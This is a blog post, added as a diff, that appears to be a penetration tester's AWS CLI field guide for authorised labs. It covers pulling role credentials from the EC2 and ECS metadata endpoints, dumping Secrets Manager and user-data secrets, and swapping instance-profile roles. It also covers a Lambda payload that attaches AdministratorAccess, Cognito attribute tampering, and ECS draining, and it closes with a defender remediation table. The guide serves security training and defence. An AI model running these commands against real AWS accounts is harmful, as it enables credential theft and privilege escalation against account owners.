@@ -1,0 +1,446 @@
+---
+title: "Attacking AWS from the CLI: IAM, EC2, Lambda, and ECS field guide"
+description: "A working set of AWS CLI commands for enumerating IAM, EC2 metadata, Lambda, Secrets Manager, SNS, SQS, Cognito, and ECS during cloud lab work, with the defender fix for each one."
+date: 2026-12-02
+tags: ["aws", "cloud", "iam", "red-team", "pentest", "cloud-security"]
+draft: false
+---
+
+> Lab notes from authorised assessments and training environments. Do not point these techniques at accounts you do not own or have written permission to test. Account IDs, IPs, and credentials in these notes are placeholders.
+
+Most of my AWS lab time follows the same pattern. I get one foothold, whether that is a web shell on an EC2 instance, a set of access keys from a repo, or a low-privilege profile, and then I work out what that identity can see and change. The CLI is faster than the console for this, and it is easier to script and to paste into notes.
+
+This is my reference list. It is grouped by where you usually start: the metadata service, then IAM, then the compute and data services that tend to hold secrets or permissions. Each section ends with what I tell defenders about it.
+
+## Starting from an EC2 instance
+
+If you have code execution on an EC2 instance, the first place I check is the instance metadata service (IMDS). It hands out temporary credentials for whatever role the instance profile carries.
+
+IMDSv1 answers a plain GET:
+
+```bash
+curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/
+curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/<role-name>
+```
+
+The second call returns `AccessKeyId`, `SecretAccessKey`, and `SessionToken`. Those three values are all you need to act as the role.
+
+IMDSv2 requires a session token first, which blocks simple SSRF and many naive shell tricks:
+
+```bash
+TOKEN=$(curl -s -X PUT "http://169.254.169.254/latest/api/token" \
+  -H "X-aws-ec2-metadata-token-ttl-seconds: 21600")
+
+curl -s -H "X-aws-ec2-metadata-token: $TOKEN" \
+  http://169.254.169.254/latest/meta-data/iam/security-credentials/
+```
+
+Basic instance context is useful too:
+
+```bash
+curl -s http://169.254.169.254/latest/meta-data/
+curl -s http://169.254.169.254/latest/meta-data/hostname
+curl -s http://169.254.169.254/latest/meta-data/local-ipv4
+```
+
+### ECS task credentials
+
+Containers on ECS get task-role credentials from a link-local endpoint, `169.254.170.2`, using the relative URI in the `AWS_CONTAINER_CREDENTIALS_RELATIVE_URI` environment variable. If you have a shell in the container, you can read them directly:
+
+```bash
+wget -qO- 169.254.170.2$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI
+```
+
+From a host where you can reach the container, exec in and run the same request:
+
+```bash
+docker exec <container-id> sh -c 'wget -qO- 169.254.170.2$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI'
+```
+
+## Using credentials you found
+
+Once you have keys, export them into the environment so the CLI uses them without a profile:
+
+```bash
+export AWS_ACCESS_KEY_ID="ASIAXXXXXXXXXXXXXXXX"
+export AWS_SECRET_ACCESS_KEY="<secret-access-key>"
+export AWS_SESSION_TOKEN="<session-token>"
+
+aws sts get-caller-identity
+```
+
+`get-caller-identity` is the first command I run on any new credential. It tells you the account and the principal ARN, and it works even when the identity has no other permissions.
+
+For longer engagements, I keep one named profile per identity so I can switch between them:
+
+```bash
+aws configure --profile iam_enum
+aws sts get-caller-identity --profile iam_enum
+```
+
+## IAM enumeration
+
+Start with who exists and what is attached to them.
+
+```bash
+aws iam list-users --profile iam_enum
+aws sts get-caller-identity --profile iam_enum
+aws iam list-attached-user-policies --user-name <user-name> --profile iam_enum
+aws iam list-user-policies --user-name <user-name> --profile iam_enum
+```
+
+Managed policies need two calls: `get-policy` gives you the default version, and `get-policy-version` gives you the document itself.
+
+```bash
+aws iam get-policy --policy-arn arn:aws:iam::123456789012:policy/<policy-name> --profile iam_enum
+aws iam get-policy-version --policy-arn arn:aws:iam::123456789012:policy/<policy-name> \
+  --version-id v1 --profile iam_enum
+```
+
+Inline user policies are easy to miss because they do not show up in the managed list:
+
+```bash
+aws iam get-user-policy --user-name <user-name> --policy-name <policy-name> --profile iam_enum
+```
+
+Roles follow the same pattern. Pull the trust policy with `get-role`, then check what is attached:
+
+```bash
+aws iam list-roles --query 'Roles[*].RoleName' --profile iam_enum
+aws iam list-attached-role-policies --role-name <role-name> --profile iam_enum
+aws iam list-role-policies --role-name <role-name> --profile iam_enum
+aws iam get-role --role-name <role-name> --profile iam_enum
+```
+
+The trust policy tells you who can assume the role. Read it for wildcards in `Principal`, and for `sts:AssumeRole` granted to accounts or services you did not expect.
+
+### MFA
+
+Listing MFA devices and enabling one for a user are both admin-level actions. In a lab, they show up when a privilege path hands you control of a user's MFA:
+
+```bash
+aws iam list-mfa-devices --user-name <user-name> --profile adminuser
+
+aws iam create-virtual-mfa-device --virtual-mfa-device-name <device-name> \
+  --bootstrap-method QRCodePNG --outfile qr.png --profile iam_priv
+
+aws iam enable-mfa-device --user-name <user-name> \
+  --serial-number arn:aws:iam::123456789012:mfa/<device-name> \
+  --authentication-code1 <code-1> --authentication-code2 <code-2> --profile iam_priv
+```
+
+AWS needs two consecutive codes from the same device to enable it, which is why both codes are required.
+
+## Instance profiles
+
+An instance profile is the wrapper that attaches an IAM role to an EC2 instance. The chain looks like this:
+
+- **IAM role**: the permissions the instance gets.
+- **Instance profile**: the container that carries the role onto EC2.
+- **EC2 instance**: pulls short-lived credentials from IMDS, so no access keys are stored on disk.
+
+Listing profiles shows what is attached where:
+
+```bash
+aws iam list-instance-profiles --profile <profile>
+```
+
+If you have `iam:RemoveRoleFromInstanceProfile` and `iam:AddRoleToInstanceProfile`, you can swap the role an instance uses. That is a privilege change, so it belongs in the reporting section with a note that it needs both permissions.
+
+```bash
+aws iam remove-role-from-instance-profile \
+  --instance-profile-name <profile-name> --role-name <old-role> --profile <profile>
+
+aws iam add-role-to-instance-profile \
+  --instance-profile-name <profile-name> --role-name <new-role> --profile <profile>
+```
+
+## EC2
+
+List instances first, then check what they expose.
+
+```bash
+aws ec2 describe-instances --region us-east-1 --profile <profile>
+```
+
+A very common misconfiguration is putting scripts, passwords, or keys in EC2 **User Data**. User Data is not hidden from anyone with `ec2:DescribeInstanceAttribute`, so check it on every instance you can see:
+
+```bash
+aws ec2 describe-instance-attribute --region us-east-1 --profile <profile> \
+  --instance-id <instance-id> --attribute userData \
+  --query 'UserData.Value' --output text | base64 -d
+```
+
+Network layout helps decide where a new instance would land:
+
+```bash
+aws ec2 describe-subnets --profile <profile> \
+  --query 'Subnets[].[SubnetId,AvailabilityZone,CidrBlock]' --output table
+
+aws ec2 describe-security-groups --profile <profile>
+```
+
+If you can create key pairs and run instances, you can launch a box with a role you want. This is a loud action, so only do it in a lab and clean up afterwards:
+
+```bash
+aws ec2 create-key-pair --key-name <key-name> --profile <profile> \
+  --query 'KeyMaterial' --output text > <key-name>.pem
+chmod 400 <key-name>.pem
+
+aws ec2 run-instances \
+  --profile <profile> \
+  --image-id <ami-id> \
+  --instance-type t3.micro \
+  --key-name <key-name> \
+  --iam-instance-profile Arn=arn:aws:iam::123456789012:instance-profile/<profile-name> \
+  --subnet-id <subnet-id> \
+  --security-group-ids <sg-id>
+
+ssh -i <key-name>.pem ubuntu@<public-ip>
+```
+
+Clean up with the **instance** ID, not the AMI ID. Passing the AMI ID here fails or, worse, leaves the test instance running:
+
+```bash
+aws ec2 terminate-instances --instance-ids <instance-id> --region us-east-1
+```
+
+## Lambda
+
+List functions and their execution roles. The role column is the part that matters:
+
+```bash
+aws lambda list-functions --region us-east-1 --profile <profile>
+aws lambda list-functions --query 'Functions[*].[FunctionName,Role]' --region us-east-1
+```
+
+If you can update the code of a function that runs with a powerful role, you can make that function do IAM work for you. This sample is from a lab where the execution role had `iam:AttachUserPolicy`:
+
+```python
+import boto3
+
+def lambda_handler(event, context):
+    iam = boto3.client('iam')
+    iam.attach_user_policy(
+        UserName='<user-name>',
+        PolicyArn='arn:aws:iam::aws:policy/AdministratorAccess'
+    )
+    return "Policy attached!"
+```
+
+Package it, create or update the function, and invoke it:
+
+```bash
+zip -r lambda_function.py.zip lambda_function.py
+
+aws lambda create-function --function-name <function-name> --runtime python3.12 \
+  --role arn:aws:iam::123456789012:role/<role-name> \
+  --handler lambda_function.lambda_handler \
+  --zip-file fileb://lambda_function.py.zip --region us-east-1
+
+aws lambda invoke --function-name <function-name> --region us-east-1 out.txt
+
+aws lambda invoke --function-name <function-name> --region us-east-1 \
+  --payload file://payload.json out.txt
+```
+
+Delete the test function when you are done:
+
+```bash
+aws lambda delete-function --function-name <function-name> --region us-east-1
+```
+
+## Secrets Manager
+
+Secrets Manager often holds database passwords and API keys. If the identity can list and read secrets, it can read all of them:
+
+```bash
+aws secretsmanager list-secrets --region us-east-1 --profile <profile>
+aws secretsmanager get-secret-value --secret-id <secret-arn> --region us-east-1 --profile <profile>
+```
+
+Read the `SecretString` field first, then check whether it contains a second set of credentials.
+
+## Elastic Beanstalk
+
+Beanstalk stores environment settings in its configuration, and those settings often include environment variables with credentials:
+
+```bash
+aws elasticbeanstalk describe-applications --region us-east-1 --profile <profile>
+
+aws elasticbeanstalk describe-environments --application-name <app-name> \
+  --region us-east-1 --profile <profile>
+
+aws elasticbeanstalk describe-configuration-settings \
+  --application-name <app-name> --environment-name <env-name> \
+  --region us-east-1 --profile <profile>
+```
+
+## SNS
+
+SNS is a publish/subscribe service. A publisher sends to a topic, and SNS fans the message out to subscribers. Subscribers can be email, SMS, SQS queues, Lambda functions, or HTTP endpoints.
+
+Enumerate topics and their subscribers:
+
+```bash
+aws sns list-topics --region us-east-1 --profile <profile>
+
+aws sns get-topic-attributes --topic-arn arn:aws:sns:us-east-1:123456789012:<topic-name> \
+  --region us-east-1 --profile <profile>
+
+aws sns list-subscriptions-by-topic --topic-arn arn:aws:sns:us-east-1:123456789012:<topic-name> \
+  --region us-east-1 --profile <profile>
+```
+
+Subscribing and unsubscribing are both state changes, so only do them on a lab topic. Confirm with the listing command after each one:
+
+```bash
+aws sns subscribe --topic-arn arn:aws:sns:us-east-1:123456789012:<topic-name> \
+  --protocol email --notification-endpoint <test-address> \
+  --region us-east-1 --profile <profile>
+
+aws sns unsubscribe --subscription-arn <subscription-arn> \
+  --region us-east-1 --profile <profile>
+```
+
+## API Gateway
+
+API Gateway is the managed front door for your backend. A deployed API URL follows a fixed shape:
+
+```
+https://<api-id>.execute-api.us-east-1.amazonaws.com/<stage>/<resource-path>
+```
+
+Find the pieces with three calls:
+
+```bash
+aws apigateway get-rest-apis --region us-east-1 --profile <profile>
+aws apigateway get-resources --rest-api-id <api-id> --region us-east-1 --profile <profile>
+aws apigateway get-stages --rest-api-id <api-id> --region us-east-1 --profile <profile>
+```
+
+If the route requires an API key, send it in the header:
+
+```bash
+curl -X GET \
+  'https://<api-id>.execute-api.us-east-1.amazonaws.com/<stage>/<resource-path>' \
+  -H 'x-api-key: <api-key>'
+```
+
+## STS and role assumption
+
+If an identity can assume a role, that role's permissions are now available to you:
+
+```bash
+aws sts assume-role --role-arn arn:aws:iam::123456789012:role/<role-name> \
+  --role-session-name <session-name> --profile <profile>
+```
+
+When the role's trust policy requires MFA, add the device serial and a current code:
+
+```bash
+aws sts assume-role --role-arn arn:aws:iam::123456789012:role/<role-name> \
+  --role-session-name <session-name> --profile <profile> \
+  --serial-number arn:aws:iam::123456789012:mfa/<device-name> \
+  --token-code <mfa-code>
+```
+
+The assume-role response has the same three fields as IMDS: key, secret, and session token. Export them and run `get-caller-identity` again to confirm the switch.
+
+## SQS
+
+Queues are often trusted for more than they should be. Look up the URL first, then check whether the identity can send to it:
+
+```bash
+aws sqs get-queue-url --queue-name <queue-name> --profile <profile>
+
+aws --profile <profile> sqs send-message \
+  --queue-url https://sqs.us-east-1.amazonaws.com/123456789012/<queue-name> \
+  --message-body '{"charge_amount": 100}'
+```
+
+The interesting part here is not the command. It is whether the consumer trusts the message body. If a worker applies `charge_amount` without checking it against the order, a message anyone can send becomes a business logic bug.
+
+## Cognito
+
+Cognito handles sign-up, sign-in, password resets, MFA, and user identity. The app client ID is public and usually sits in the front-end JavaScript, so you can start from the page source.
+
+Sign-up and confirmation with a public client ID:
+
+```bash
+aws cognito-idp sign-up --client-id <client-id> \
+  --username <test-email> --password '<test-password>' \
+  --user-attributes '[{"Name":"given_name","Value":"Jane"},{"Name":"family_name","Value":"Doe"}]'
+
+aws cognito-idp confirm-sign-up --client-id <client-id> \
+  --username <test-email> --confirmation-code <code>
+```
+
+If the app trusts user-writable attributes, updating a custom attribute with an access token can change what the app thinks you are:
+
+```bash
+aws cognito-idp update-user-attributes --access-token "<access-token>" \
+  --user-attributes Name="custom:access",Value="admin"
+```
+
+Custom attributes that control authorisation should be read-only to the user. Where the app needs them, the server should set them, not the client.
+
+## ECS
+
+ECS runs containers in clusters. The pieces are:
+
+- **Cluster**: the group of resources where containers run.
+- **Task definition**: the blueprint, with image, CPU, memory, ports, environment variables, and the IAM task role.
+- **Task**: a running instance of a task definition.
+- **Service**: keeps a set number of tasks running and replaces failed ones.
+- **Task role**: the permissions the app inside the container gets, such as S3, Secrets Manager, or DynamoDB.
+
+Enumerate clusters, services, and tasks:
+
+```bash
+aws ecs list-clusters --region us-east-1 --profile <profile>
+aws ecs describe-clusters --clusters <cluster-name> --profile <profile>
+aws ecs list-tasks --cluster <cluster-name> --profile <profile>
+aws ecs list-services --cluster <cluster-name> --profile <profile>
+aws ecs describe-services --cluster <cluster-name> \
+  --services <service-name> --profile <profile>
+```
+
+In `describe-services`, check `schedulingStrategy`. A `REPLICA` service gets rescheduled onto another container instance if its host goes away. That matters when you want to move a task off a host you do not control.
+
+To see which container instance runs each task, use the task ARNs from `list-tasks`:
+
+```bash
+aws ecs describe-tasks --cluster <cluster-name> \
+  --tasks <task-arn-1> <task-arn-2> \
+  --query "tasks[*].{Service:group,Container:containers[0].name,Host:containerInstanceArn}" \
+  --output table
+```
+
+With enough permissions, you can drain a container instance so ECS reschedules its tasks elsewhere:
+
+```bash
+aws ecs update-container-instances-state --cluster <cluster-name> \
+  --container-instances <container-instance-arn> --status DRAINING --profile <profile>
+```
+
+Set it back to `ACTIVE` when you are finished, or the cluster stays partly drained.
+
+## What I tell defenders
+
+Most of these commands work because someone gave an identity more access than the task needed. The fixes are dull, and they hold up:
+
+| Area | Common mistake | Fix |
+|------|----------------|-----|
+| IMDS | IMDSv1 still enabled, so any SSRF returns role keys | Require IMDSv2 (`HttpTokens=required`) on every instance |
+| IAM | Wildcard `Action` or `Resource`, `AdministratorAccess` on app roles | Least privilege, and use IAM Access Analyzer to find unused grants |
+| Trust policy | `Principal: "*"` or accounts you do not own | Scope the principal to exact role ARNs and add conditions |
+| `iam:Attach*` / `iam:PutRolePolicy` | Lambda or app roles that can change IAM | Remove these, or add a permissions boundary |
+| EC2 User Data | Passwords and keys in plain text | Pull secrets from Secrets Manager or SSM Parameter Store at boot |
+| Secrets Manager | `secretsmanager:*` granted to broad roles | Scope `GetSecretValue` to exact secret ARNs |
+| Beanstalk / ECS env vars | Credentials in environment variables | Reference secrets by ARN, not by value |
+| SNS / SQS | Topic or queue policies open to `*` | Restrict the policy and validate every message body on the consumer |
+| Cognito | Custom authorisation attributes writable by the user | Make them read-only from the client side and set them server-side |
+| ECS | Task roles with more permissions than the app needs | One task role per service, scoped to what that service calls |
+
+Turn on CloudTrail in every region, and alert on `CreateAccessKey`, `AttachUserPolicy`, `AddRoleToInstanceProfile`, `RunInstances` from unfamiliar keys, and `UpdateAssumeRolePolicy`. For posture checks, [Prowler](https://github.com/prowler-cloud/prowler) and [ScoutSuite](https://github.com/nccgroup/ScoutSuite) both audit an account and are a good starting point. Treat their IAM findings as a list to triage, not a finished report.
